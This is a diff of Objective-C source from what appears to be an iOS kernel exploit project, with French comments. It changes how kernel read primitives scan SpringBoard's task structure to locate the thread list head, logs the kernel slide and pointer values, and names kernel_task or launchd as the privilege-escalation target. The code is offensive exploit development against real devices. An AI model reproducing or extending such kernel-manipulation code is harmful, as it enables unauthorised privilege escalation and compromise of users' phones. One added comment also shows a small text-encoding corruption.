@@ -1660,11 +1660,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v143: B1b -- MESURE PURE: ou est la tete de liste des threads ?
+    // v144: B1b -- MESURE PURE: ou est la tete de liste des threads ?
     //
     // v142 a montre que task+0x50 n'est PAS la liste des threads : le pointeur
     // qu'on y lit menerait a une structure de systeme de fichiers (premier mot
-    // = « apfs_ckp »).  Nos notes le disaient deja : v17 avait infirme
+    // = Â« apfs_ckp Â»).  Nos notes le disaient deja : v17 avait infirme
     // task_threads = 0x50, et je l'ai reutilise a tort.
     //
     // Signature exacte d'une tete de liste doublement chainee : pour un champ a
@@ -1702,7 +1702,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         KRWInfo info = krw_info();
         uint64_t slide = info.kernelSlide;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v143 slide=%#llx selfpid=%d cible=%u",
+            @"B1b_SYNC v144 slide=%#llx selfpid=%d cible=%u",
             slide, getpid(), kTargetPid]];
 
         // ===== S1: le proc de SpringBoard, par le hash PID, garde =====
@@ -1768,11 +1768,24 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:[NSString stringWithFormat:
             @"S2 proc=%#llx task=%#llx ops=%d", targetProc, task, b1bOps]];
 
+        // v144 : la tranche est pilotee par KRW_TASK_CHUNK (0..3).  La tache fait
+        // ~0x6c8 octets et la tete de liste des threads n'est pas dans
+        // task+0x00..0x100 (v144) : on scanne par tranches de 0x180 octets, un
+        // seul build, quatre runs.
+        NSString *chunkEnv = [NSProcessInfo.processInfo.environment
+            objectForKey:@"KRW_TASK_CHUNK"];
+        long chunk = chunkEnv.length ? strtol(chunkEnv.UTF8String, NULL, 0) : 0;
+        if (chunk < 0) chunk = 0;
+        if (chunk > 3) chunk = 3;
+        uint64_t chunkBase = task + 0x100 + (uint64_t)chunk * 0x180;
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S2_CHUNK chunk=%ld base=%#llx (task+%#llx) ops=%d",
+            chunk, chunkBase, (uint64_t)(0x100 + chunk * 0x180), b1bOps]];
         uint64_t fields[32];
         uint64_t fieldAddr[32];
         int nField = 0;
-        for (int w = 0; w < 16 && b1bOps < B1B_BUDGET - 14; w++) {
-            uint64_t addr = task + (uint64_t)w * 16;
+        for (int w = 0; w < 24 && b1bOps < B1B_BUDGET - 14; w++) {
+            uint64_t addr = chunkBase + (uint64_t)w * 16;
             if (!safe(addr)) continue;
             uint64_t pair[2] = {0, 0};
             int st = krw_kreadbuf(addr, pair, sizeof(pair));
@@ -1782,8 +1795,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 uint64_t v = pair[k];
                 uint64_t d = dec39(v);
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S2_W task+%#04x=%#llx canon=%d dec=%#llx",
-                    w * 16 + k * 8, v, safe(v) ? 1 : 0, d]];
+                    @"S2_W task+%#04llx=%#llx canon=%d dec=%#llx",
+                    (unsigned long long)(addr - task + (uint64_t)k * 8), v,
+                    safe(v) ? 1 : 0, d]];
                 if (safe(d) && nField < 32) {
                     fields[nField] = d;
                     fieldAddr[nField] = addr + (uint64_t)k * 8;
@@ -1814,7 +1828,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v143: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v144: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
